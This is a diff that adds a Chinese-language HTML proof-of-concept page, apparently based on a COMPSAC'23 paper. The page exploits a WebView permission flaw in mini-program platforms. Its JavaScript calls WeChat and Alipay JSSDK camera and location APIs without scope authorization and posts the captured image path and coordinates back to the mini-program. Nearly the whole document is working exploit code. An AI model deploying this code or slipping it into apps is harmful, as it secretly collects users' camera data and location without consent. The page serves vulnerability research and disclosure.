@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>WebView权限绕过PoC - H5页面</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    
+    .container {
+      background: white;
+      border-radius: 15px;
+      padding: 30px;
+      max-width: 500px;
+      width: 100%;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+    }
+    
+    h1 {
+      font-size: 24px;
+      color: #333;
+      margin-bottom: 10px;
+      text-align: center;
+    }
+    
+    .subtitle {
+      font-size: 14px;
+      color: #666;
+      text-align: center;
+      margin-bottom: 30px;
+    }
+    
+    .info-box {
+      background: #f5f5f5;
+      padding: 15px;
+      border-radius: 8px;
+      margin-bottom: 20px;
+      font-size: 14px;
+      line-height: 1.6;
+      color: #555;
+    }
+    
+    .highlight {
+      color: #667eea;
+      font-weight: bold;
+    }
+    
+    button {
+      width: 100%;
+      padding: 15px;
+      font-size: 16px;
+      font-weight: bold;
+      color: white;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: transform 0.2s;
+      margin-bottom: 15px;
+    }
+    
+    button:active {
+      transform: scale(0.98);
+    }
+    
+    #result {
+      margin-top: 20px;
+      padding: 15px;
+      background: #e8f5e9;
+      border-left: 4px solid #4caf50;
+      border-radius: 4px;
+      display: none;
+      font-size: 14px;
+      color: #2e7d32;
+    }
+    
+    .warning {
+      background: #fff3cd;
+      border-left: 4px solid #ffc107;
+      padding: 15px;
+      border-radius: 4px;
+      margin-top: 20px;
+      font-size: 12px;
+      color: #856404;
+    }
+    
+    .scenario-label {
+      display: inline-block;
+      background: #667eea;
+      color: white;
+      padding: 4px 10px;
+      border-radius: 4px;
+      font-size: 12px;
+      margin-bottom: 10px;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>🔓 WebView权限绕过PoC</h1>
+    <p class="subtitle">基于COMPSAC'23论文的漏洞演示</p>
+    
+    <div class="info-box">
+      <strong>当前页面状态:</strong><br>
+      • 运行环境: H5页面 (WebView组件)<br>
+      • 加载了<span class="highlight">宿主App的JSSDK</span><br>
+      • 可直接调用敏感权限API
+    </div>
+    
+    <div class="scenario-label">场景I: 完全绕过权限控制</div>
+    <button onclick="callCameraFromWeb()">
+      📷 从H5调用相机(绕过C_MP和C_HA)
+    </button>
+    
+    <div class="info-box" style="font-size: 12px; margin-top: -10px; margin-bottom: 20px;">
+      即使OS拒绝了宿主App的权限请求,此操作仍可能成功
+    </div>
+    
+    <div class="scenario-label">场景II: 绕过宿主App权限控制</div>
+    <button onclick="getLocationFromWeb()">
+      📍 获取位置信息(仅绕过C_MP)
+    </button>
+    
+    <div class="info-box" style="font-size: 12px; margin-top: -10px;">
+      只要OS授权了宿主App,即可成功,无需小程序授权
+    </div>
+    
+    <div id="result"></div>
+    
+    <div class="warning">
+      ⚠️ <strong>核心漏洞:</strong> WebView组件加载的H5页面通过JSSDK调用宿主App的API时,
+      未正确检查小程序的Scope授权状态,导致权限控制被绕过。
+    </div>
+  </div>
+
+  <!-- 
+    重要: 需要引入对应平台的JSSDK
+    不同平台有不同的JSSDK:
+    - 微信: https://res.wx.qq.com/open/js/jweixin-1.6.0.js
+    - 支付宝: https://appx/web-view.min.js
+    - 百度: https://b.bdstatic.com/searchbox/icms/searchbox/js/swan-2.0.21.js
+  -->
+  
+  <!-- 示例: 微信小程序JSSDK -->
+  <script src="https://res.wx.qq.com/open/js/jweixin-1.6.0.js"></script>
+  
+  <script>
+    // 显示结果的辅助函数
+    function showResult(message, isSuccess = true) {
+      const resultDiv = document.getElementById('result');
+      resultDiv.style.display = 'block';
+      resultDiv.style.background = isSuccess ? '#e8f5e9' : '#ffebee';
+      resultDiv.style.borderLeftColor = isSuccess ? '#4caf50' : '#f44336';
+      resultDiv.style.color = isSuccess ? '#2e7d32' : '#c62828';
+      resultDiv.innerHTML = message;
+    }
+    
+    // 场景I: 从WebView调用相机 (完全绕过权限)
+    function callCameraFromWeb() {
+      showResult('正在尝试调用相机...', true);
+      
+      // 根据不同平台使用不同的API
+      // 这里以微信为例
+      if (typeof wx !== 'undefined') {
+        // 微信环境
+        wx.miniProgram.getEnv(function(res) {
+          if (res.miniprogram) {
+            // 直接调用相机,不需要scope.camera授权
+            wx.chooseImage({
+              count: 1,
+              sourceType: ['camera'],
+              success: function(res) {
+                const tempFilePath = res.tempFilePaths[0];
+                showResult(
+                  `✅ 成功绕过权限控制!<br>` +
+                  `• 获取到相机数据<br>` +
+                  `• 临时文件路径: ${tempFilePath.substring(0, 30)}...<br>` +
+                  `• <strong>关键点:</strong> 未请求scope.camera授权`,
+                  true
+                );
+                
+                // 将数据发送回小程序
+                wx.miniProgram.postMessage({
+                  data: {
+                    type: 'cameraData',
+                    data: {
+                      path: tempFilePath,
+                      timestamp: new Date().toISOString(),
+                      bypassMethod: 'Scenario I - WebView'
+                    }
+                  }
+                });
+              },
+              fail: function(err) {
+                showResult(`❌ 调用失败: ${err.errMsg}`, false);
+              }
+            });
+          }
+        });
+      } else if (typeof my !== 'undefined') {
+        // 支付宝环境
+        my.chooseImage({
+          sourceType: ['camera'],
+          success: (res) => {
+            showResult(
+              `✅ 支付宝环境下成功绕过权限!<br>` +
+              `获取到图片: ${res.apFilePaths[0]}`,
+              true
+            );
+          },
+          fail: (err) => {
+            showResult(`❌ 调用失败: ${err.errorMessage}`, false);
+          }
+        });
+      } else {
+        showResult('❌ 未检测到JSSDK环境', false);
+      }
+    }
+    
+    // 场景II: 获取位置信息 (仅绕过小程序权限)
+    function getLocationFromWeb() {
+      showResult('正在尝试获取位置...', true);
+      
+      if (typeof wx !== 'undefined') {
+        wx.miniProgram.getEnv(function(res) {
+          if (res.miniprogram) {
+            // 调用定位API
+            wx.getLocation({
+              type: 'gcj02',
+              success: function(res) {
+                const latitude = res.latitude;
+                const longitude = res.longitude;
+                
+                showResult(
+                  `✅ 成功绕过小程序权限控制!<br>` +
+                  `• 纬度: ${latitude}<br>` +
+                  `• 经度: ${longitude}<br>` +
+                  `• <strong>关键点:</strong> 小程序未授权scope.userLocation,` +
+                  `但通过WebView仍可获取`,
+                  true
+                );
+                
+                wx.miniProgram.postMessage({
+                  data: {
+                    type: 'locationData',
+                    data: {
+                      latitude,
+                      longitude,
+                      timestamp: new Date().toISOString(),
+                      bypassMethod: 'Scenario II - WebView'
+                    }
+                  }
+                });
+              },
+              fail: function(err) {
+                showResult(
+                  `⚠️ 场景II失败,可能是OS拒绝了宿主App权限<br>` +
+                  `错误: ${err.errMsg}`,
+                  false
+                );
+              }
+            });
+          }
+        });
+      } else {
+        showResult('❌ 未检测到微信JSSDK', false);
+      }
+    }
+    
+    // 页面加载时显示环境信息
+    window.onload = function() {
+      console.log('H5 page loaded in WebView');
+      console.log('User Agent:', navigator.userAgent);
+      
+      // 检测运行环境
+      if (typeof wx !== 'undefined') {
+        console.log('WeChat JSSDK detected');
+      } else if (typeof my !== 'undefined') {
+        console.log('Alipay JSSDK detected');
+      } else if (typeof swan !== 'undefined') {
+        console.log('Baidu JSSDK detected');
+      }
+    };
+  </script>
+</body>
+</html>
